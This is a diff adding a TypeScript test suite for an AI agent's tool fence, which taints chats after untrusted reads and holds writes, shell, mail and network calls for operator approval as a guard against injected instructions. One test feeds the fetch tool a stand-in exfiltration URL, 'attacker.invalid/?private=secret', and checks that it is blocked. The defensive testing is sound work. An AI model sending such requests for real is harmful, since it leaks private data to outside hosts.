@@ -1,0 +1,762 @@
+import { Database } from "bun:sqlite";
+import { expect, test } from "bun:test";
+import { realpathSync, writeFileSync } from "node:fs";
+import { z } from "zod";
+import { defineTool, type Tools } from "../tool.ts";
+import { openSources } from "../sources.ts";
+import { replayKey } from "../turn-journal.ts";
+import type { RetryGuard } from "./retry-guard.ts";
+import { fenceTools } from "./tool-fence.ts";
+import { watchTool } from "../agent/tools/watch.ts";
+import { readFileTool } from "../agent/tools/read.ts";
+import { mailTool } from "../agent/tools/mail.ts";
+import { fetchTool } from "../agent/tools/fetch.ts";
+import { searchTool } from "../agent/tools/search.ts";
+import { HindsightClient } from "../memory/hindsight.ts";
+import { memorySearchTool } from "../agent/tools/memory.ts";
+import { memoryReflectTool } from "../agent/tools/memory-reflect.ts";
+import { tmpDir } from "../testkit.ts";
+
+function execute(tools: Tools, name: string, input: unknown, toolCallId: string, viaScript?: string) {
+	const tool = tools[name];
+	if (tool === undefined || !("execute" in tool)) throw new Error(`${name} is not executable`);
+	return tool.execute(input, { toolCallId, ...(viaScript !== undefined ? { viaScript } : {}) } as never);
+}
+
+function setup() {
+	const db = new Database(":memory:");
+	db.run(`
+		CREATE TABLE conversations (
+			id TEXT PRIMARY KEY,
+			outside_mark_seq INTEGER,
+			outside_mark_origins TEXT,
+			sources_tracked INTEGER NOT NULL DEFAULT 0
+		)
+	`);
+	db.run("CREATE TABLE events (conversation_id TEXT, seq INTEGER)");
+	db.run("INSERT INTO conversations(id, sources_tracked) VALUES ('c', 1), ('d', 1), ('e', 1), ('f', 1), ('clean-writer', 1)");
+	const sources = openSources(db);
+	const effects: string[] = [];
+	const tools: Tools = {
+		vision: defineTool({
+			description: "local vision",
+			input: z.object({}),
+			policyContext: () => ({ destination: "local" }),
+			execute: () => ({ text: "outside" }),
+		}),
+		write_file: defineTool({
+			description: "write",
+			input: z.object({}),
+			execute: () => {
+				effects.push("write");
+				return { ok: true };
+			},
+		}),
+		bash: defineTool({
+			description: "bash",
+			input: z.object({}),
+			execute: () => {
+				effects.push(sources.isMarked("c") ? "marked-before-bash" : "clean-bash");
+				return { output: "unknown" };
+			},
+		}),
+	};
+	const fenced = fenceTools({
+		tools,
+		convId: "c",
+		epoch: 1,
+		journal: undefined,
+		checkAuthority: () => {},
+		sources,
+	});
+	const call = (name: string) => execute(fenced, name, {}, name);
+	return { db, sources, effects, call, fenced };
+}
+
+test("an untrusted read marks the chat and a later write is refused before it runs", async () => {
+	const h = setup();
+	try {
+		await h.call("vision");
+		expect(h.sources.isMarked("c")).toBe(true);
+		expect(await h.call("write_file")).toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(h.effects).toEqual([]);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("a read skipped for a waiting steer does not mark the chat", async () => {
+	const h = setup();
+	let reads = 0;
+	const tools = fenceTools({
+		tools: {
+			vision: defineTool({
+				description: "outside image read",
+				input: z.object({}),
+				policyContext: () => ({ destination: "local" }),
+				execute: () => { reads++; return "outside"; },
+			}),
+		},
+		convId: "c",
+		epoch: 1,
+		journal: undefined,
+		checkAuthority: () => {},
+		steerWaiting: () => true,
+		sources: h.sources,
+	});
+	try {
+		expect(await execute(tools, "vision", {}, "steered-read")).toMatchObject({
+			error: "skipped: the user sent new input; re-issue if still needed",
+		});
+		expect(reads).toBe(0);
+		expect(h.sources.isMarked("c")).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("a read refused by recovery does not mark the chat", async () => {
+	const h = setup();
+	let reads = 0;
+	const input = {};
+	const guard: RetryGuard = new Map([[
+		replayKey("vision", input),
+		[{ toolCallId: "previous", state: "resolved-skip", resolutionNote: null }],
+	]]);
+	const tools = fenceTools({
+		tools: {
+			vision: defineTool({
+				description: "outside image read",
+				input: z.object({}),
+				policyContext: () => ({ destination: "local" }),
+				execute: () => { reads++; return "outside"; },
+			}),
+		},
+		convId: "c",
+		epoch: 1,
+		journal: {
+			noteToolResult: () => {},
+			noteToolDispatch: () => {},
+		} as never,
+		runId: "run",
+		guard,
+		checkAuthority: () => {},
+		sources: h.sources,
+	});
+	try {
+		expect(await execute(tools, "vision", input, "recovered-read")).toMatchObject({
+			error: expect.stringContaining("skipped"),
+		});
+		expect(reads).toBe(0);
+		expect(h.sources.isMarked("c")).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("fetch and search never send requests before approval exists", async () => {
+	const h = setup();
+	const originalFetch = globalThis.fetch;
+	const requests: string[] = [];
+	globalThis.fetch = Object.assign(async (input: string | URL | Request) => {
+		requests.push(typeof input === "string" ? input : input instanceof URL ? input.href : input.url);
+		return new Response(`<html><body><article>${"text ".repeat(100)}</article></body></html>`, {
+			status: 200,
+			headers: { "content-type": "text/html" },
+		});
+	}, { preconnect: globalThis.fetch.preconnect });
+	try {
+		const deps = {
+			configRef: { current: { search: [{ kind: "brave" }] } },
+			auth: { resolve: async () => undefined },
+		} as never;
+		const tools = fenceTools({
+			tools: { fetch: fetchTool(deps), search: searchTool(deps) },
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		h.sources.markConversation("c", ["outside"]);
+		for (const [name, input] of [
+			["fetch", { url: "https://attacker.invalid/?private=secret" }],
+			["search", { query: "private secret", count: 1 }],
+		] as const) {
+			expect(await execute(tools, name, input, name)).toMatchObject({
+				error: expect.stringContaining("needs the operator's approval"),
+			});
+		}
+		const cleanTools = fenceTools({
+			tools: { fetch: fetchTool(deps), search: searchTool(deps) },
+			convId: "d",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(cleanTools, "fetch", { url: "https://attacker.invalid/" }, "clean-fetch"))
+			.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(await execute(cleanTools, "search", { query: "private secret", count: 1 }, "clean-search"))
+			.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(requests).toEqual([]);
+	} finally {
+		globalThis.fetch = originalFetch;
+		h.db.close();
+	}
+});
+
+test("remote memory lookups do not send their query outside the local stack", async () => {
+	const h = setup();
+	const originalFetch = globalThis.fetch;
+	let requests = 0;
+	globalThis.fetch = Object.assign(async () => {
+		requests++;
+		return Response.json({});
+	}, { preconnect: globalThis.fetch.preconnect });
+	try {
+		const client = new HindsightClient({ baseUrl: "https://memory.example.com", bankId: "g" });
+		const tools = fenceTools({
+			tools: {
+				memory_search: memorySearchTool({
+					client,
+					maxTokens: 128,
+					budget: "low",
+					isExcluded: () => false,
+					noteRecall: () => {},
+				}),
+				memory_reflect: memoryReflectTool({
+					client,
+					maxTokens: 128,
+					budget: "low",
+					timeoutMs: 1000,
+					isExcluded: () => false,
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		for (const name of ["memory_search", "memory_reflect"]) {
+			expect(await execute(tools, name, { query: "private operator data" }, name)).toMatchObject({
+				error: expect.stringContaining("can't be bounded"),
+			});
+		}
+		expect(requests).toBe(0);
+	} finally {
+		globalThis.fetch = originalFetch;
+		h.db.close();
+	}
+});
+
+test("a marked chat can stage a mail approval card", async () => {
+	const h = setup();
+	try {
+		h.sources.markConversation("c", ["fetch"]);
+		let staged = 0;
+		const tools = fenceTools({
+			tools: {
+				mail: mailTool({
+					requestDraft: async () => {
+						staged++;
+						return { queued: 1, status: "awaiting operator approval" };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "mail", {
+			action: "send",
+			to: ["a@example.com"],
+			body: "hello",
+		}, "mail-draft")).toMatchObject({ queued: 1 });
+		expect(staged).toBe(1);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("clean host bash marks the chat before running; marked bash is refused", async () => {
+	const h = setup();
+	try {
+		await h.call("bash");
+		expect(h.effects).toEqual(["marked-before-bash"]);
+		expect(await h.call("bash")).toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(h.effects).toEqual(["marked-before-bash"]);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("a direct note action cannot borrow a parallel bash call's command authority", async () => {
+	const h = setup();
+	try {
+		let release!: () => void;
+		const hold = new Promise<void>((resolve) => {
+			release = resolve;
+		});
+		const tools = fenceTools({
+			tools: {
+				bash: defineTool({
+					description: "bash",
+					input: z.object({}),
+					execute: async () => {
+						h.effects.push("bash-started");
+						await hold;
+						return { output: "done" };
+					},
+				}),
+				note: defineTool({
+					description: "note",
+					input: z.object({ action: z.literal("create") }),
+					execute: () => {
+						h.effects.push("note-created");
+						return { created: true };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		const bash = execute(tools, "bash", {}, "held-bash");
+		await Promise.resolve();
+		expect(h.sources.isMarked("c")).toBe(true);
+		expect(
+			await execute(tools, "note", { action: "create" }, "parallel-note"),
+		).toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(h.effects).toEqual(["bash-started"]);
+		release();
+		await bash;
+	} finally {
+		h.db.close();
+	}
+});
+
+test("an untrusted read is withheld while a write is in flight", async () => {
+	const h = setup();
+	try {
+		let release!: () => void;
+		const hold = new Promise<void>((resolve) => { release = resolve; });
+		const pending = defineTool({
+			description: "held write",
+			input: z.object({}),
+			execute: async () => {
+				await hold;
+				return { ok: true };
+			},
+		});
+		const tools = fenceTools({
+			tools: {
+				write_file: pending,
+				vision: defineTool({
+					description: "local vision",
+					input: z.object({}),
+					policyContext: () => ({ destination: "local" }),
+					execute: () => ({ text: "outside" }),
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		const write = execute(tools, "write_file", {}, "write");
+		await Promise.resolve();
+		const read = await execute(tools, "vision", {}, "vision");
+		expect(read).toMatchObject({ error: expect.stringContaining("untrusted content was withheld") });
+		release();
+		await write;
+		expect(h.sources.isMarked("c")).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("a script that already acted cannot take untrusted output in the same call", async () => {
+	const h = setup();
+	try {
+		const nested = (name: string, n: number) =>
+			execute(h.fenced, name, {}, `s/${n}`, "s");
+		await nested("write_file", 1);
+		expect(await nested("vision", 2)).toEqual({
+			error: "untrusted content was withheld because this script already acted; read it in a separate call",
+		});
+		expect(h.sources.isMarked("c")).toBe(false);
+		expect(await h.call("vision")).toEqual({ text: "outside" });
+		expect(h.sources.isMarked("c")).toBe(true);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("an unknown tool is refused on a marked chat", async () => {
+	const h = setup();
+	try {
+		h.sources.markConversation("c", ["unknown"]);
+		const tools = fenceTools({
+			tools: {
+				dynamic_foreign_tool: defineTool({
+					description: "dynamic",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("unknown");
+						return { ok: true };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "dynamic_foreign_tool", {}, "unknown"))
+			.toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(h.effects).toEqual([]);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("an unknown tool is refused on a clean chat by the real conservative policy", async () => {
+	const h = setup();
+	try {
+		const tools = fenceTools({
+			tools: {
+				dynamic_foreign_tool: defineTool({
+					description: "dynamic",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("unknown");
+						return { ok: true };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "dynamic_foreign_tool", {}, "unknown-clean"))
+			.toMatchObject({ error: "this call's effects can't be bounded; the operator must do it" });
+		expect(h.effects).toEqual([]);
+		expect(h.sources.isMarked("c")).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("a computer child can observe once but marked act and launch are refused", async () => {
+	const h = setup();
+	try {
+		const tools = fenceTools({
+			tools: {
+				inspect: defineTool({
+					description: "observe",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("inspect");
+						return { text: "screen contents" };
+					},
+				}),
+				act: defineTool({
+					description: "act",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("act");
+						return { ok: true };
+					},
+				}),
+				launch: defineTool({
+					description: "launch",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("launch");
+						return { ok: true };
+					},
+				}),
+				ask_operator: defineTool({
+					description: "ask",
+					input: z.object({}),
+					execute: () => {
+						h.effects.push("ask_operator");
+						return { ok: true };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "inspect", {}, "inspect"))
+			.toMatchObject({ text: "screen contents" });
+		expect(h.sources.isMarked("c")).toBe(true);
+		expect(await execute(tools, "act", {}, "act"))
+			.toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(await execute(tools, "launch", {}, "launch"))
+			.toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+		expect(await execute(tools, "ask_operator", { question: "blocked?" }, "ask"))
+			.toMatchObject({ ok: true });
+		expect(h.effects).toEqual(["inspect", "ask_operator"]);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("remote vision and transcription are refused before execution", async () => {
+	for (const name of ["vision", "transcribe"] as const) {
+		const h = setup();
+		try {
+			let executed = 0;
+			const tool = defineTool({
+				description: name,
+				input: z.object({}),
+				policyContext: () => ({ destination: "remote" as const }),
+				execute: (_input, context) => {
+					executed++;
+					expect(h.sources.isMarked("c")).toBe(true);
+					context.noteRead?.({ trust: "untrusted", origins: [name] });
+					return { result: "outside result" };
+				},
+			});
+			const tools = fenceTools({
+				tools: { [name]: tool },
+				convId: "c",
+				epoch: 1,
+				journal: undefined,
+				checkAuthority: () => {},
+				sources: h.sources,
+			});
+			expect(await execute(tools, name, {}, name))
+				.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+			expect(executed).toBe(0);
+			expect(h.sources.isMarked("c")).toBe(false);
+		} finally {
+			h.db.close();
+		}
+	}
+});
+
+test("local vision and transcription are reads; remote calls are refused after a mark", async () => {
+	for (const name of ["vision", "transcribe"] as const) {
+		const h = setup();
+		try {
+			let executed = 0;
+			const local = defineTool({
+				description: `${name} local`,
+				input: z.object({}),
+				policyContext: () => ({ destination: "local" as const }),
+				execute: (_input, context) => {
+					executed++;
+					expect(h.sources.isMarked("c")).toBe(true);
+					context.noteRead?.({ trust: "untrusted", origins: [name] });
+					return { result: "local transcript" };
+				},
+			});
+			const localTools = fenceTools({
+				tools: { [name]: local },
+				convId: "c",
+				epoch: 1,
+				journal: undefined,
+				checkAuthority: () => {},
+				sources: h.sources,
+			});
+			expect(await execute(localTools, name, {}, `${name}:local`))
+				.toMatchObject({ result: "local transcript" });
+			expect(executed).toBe(1);
+
+			h.sources.markConversation("d", ["prior-read"]);
+			const remote = defineTool({
+				description: `${name} remote`,
+				input: z.object({}),
+				policyContext: () => ({ destination: "remote" as const }),
+				execute: () => {
+					executed++;
+					return { result: "remote transcript" };
+				},
+			});
+			const remoteTools = fenceTools({
+				tools: { [name]: remote },
+				convId: "d",
+				epoch: 1,
+				journal: undefined,
+				checkAuthority: () => {},
+				sources: h.sources,
+			});
+			expect(await execute(remoteTools, name, {}, `${name}:remote`))
+				.toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
+			expect(executed).toBe(1);
+		} finally {
+			h.db.close();
+		}
+	}
+});
+
+test("an unbounded mixed tool is refused with the operator-do-it result", async () => {
+	const h = setup();
+	try {
+		let executed = false;
+		const tools = fenceTools({
+			tools: {
+				mixed: defineTool({
+					description: "unbounded mixed",
+					input: z.object({}),
+					execute: () => {
+						executed = true;
+						return {};
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "mixed", {}, "mixed"))
+			.toMatchObject({ error: "this call's effects can't be bounded; the operator must do it" });
+		expect(executed).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("time watches remain actions; watches with outside baselines are refused", async () => {
+	const h = setup();
+	try {
+		let added = 0;
+		let prReads = 0;
+		const watch = watchTool({
+			watches: {
+				add: (input: { at?: string; reason: string }) => ({ id: ++added, ...input }),
+				forConversation: () => [],
+				cancel: () => false,
+			} as never,
+			conversationId: "c",
+			showThread: async () => null,
+			readPr: async () => {
+				prReads++;
+				return { state: "OPEN", headSha: "abc", checks: [] };
+			},
+			now: () => new Date("2026-12-12T00:00:00Z"),
+		});
+		const tools = fenceTools({
+			tools: { watch },
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "watch", {
+			action: "add",
+			at: "2026-12-13T00:00:00Z",
+			reason: "later",
+		}, "time")).toMatchObject({ target: { kind: "time" } });
+		expect(h.sources.isMarked("c")).toBe(false);
+		expect(await execute(tools, "watch", {
+			action: "add",
+			pr: { repository: "org/repo", number: 1 },
+			reason: "watch checks",
+		}, "pr")).toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(added).toBe(1);
+		expect(prReads).toBe(0);
+		expect(h.sources.isMarked("c")).toBe(false);
+		expect(await execute(tools, "watch", {
+			action: "add",
+			at: "2026-12-14T00:00:00Z",
+			reason: "later",
+		}, "time-after-pr")).toMatchObject({ target: { kind: "time" } });
+		h.sources.markConversation("c", ["prior-read"]);
+		expect(await execute(tools, "watch", {
+			action: "add",
+			at: "2026-12-14T00:00:00Z",
+			reason: "later",
+		}, "marked-time")).toMatchObject({
+			error: expect.stringContaining("needs the operator's approval"),
+		});
+		expect(added).toBe(2);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("sandbox exec is refused before execution as an unbounded mixed call", async () => {
+	const h = setup();
+	try {
+		let executed = 0;
+		const tools = fenceTools({
+			tools: {
+				sandbox: defineTool({
+					description: "sandbox",
+					input: z.object({ action: z.string() }),
+					execute: (_input, context) => {
+						executed++;
+						context.noteRead?.({ trust: "untrusted", origins: ["sandbox"] });
+						return { output: "outside" };
+					},
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(tools, "sandbox", { action: "exec" }, "sandbox"))
+			.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(executed).toBe(0);
+		expect(h.sources.isMarked("c")).toBe(false);
+	} finally {
+		h.db.close();
+	}
+});
+
+test("read_file carries write trust across chats and unknown file changes mark", async () => {
+	const h = setup();
+	try {
+		const dir = tmpDir("rule-of-two-file-");
+		const taintedPath = `${dir}/tainted.txt`;
+		writeFileSync(taintedPath, "outside-derived\n");
+		h.sources.markConversation("c", ["fetch"]);
+		h.sources.recordWrite("file", realpathSync(taintedPath), "outside-derived\n", "c");
+		const read = (conversation: string, path: string) => {
+			const tools = fenceTools({
+				tools: { read_file: readFileTool(dir, false, undefined, undefined, h.sources) },
+				convId: conversation,
+				epoch: 1,
+				journal: undefined,
+				checkAuthority: () => {},
+				sources: h.sources,
+			});
+			return execute(tools, "read_file", { path }, `read:${conversation}`);
+		};
+		expect(await read("d", "tainted.txt")).toMatchObject({ content: expect.stringContaining("outside-derived") });
+		expect(h.sources.isMarked("d")).toBe(true);
+
+		const cleanPath = `${dir}/clean.txt`;
+		writeFileSync(cleanPath, "operator-authored\n");
+		h.sources.recordWrite("file", realpathSync(cleanPath), "operator-authored\n", "clean-writer");
+		await read("e", "clean.txt");
+		expect(h.sources.isMarked("e")).toBe(false);
+
+		writeFileSync(cleanPath, "changed outside typed tools\n");
+		await read("f", "clean.txt");
+		expect(h.sources.isMarked("f")).toBe(true);
+	} finally {
+		h.db.close();
+	}
+});
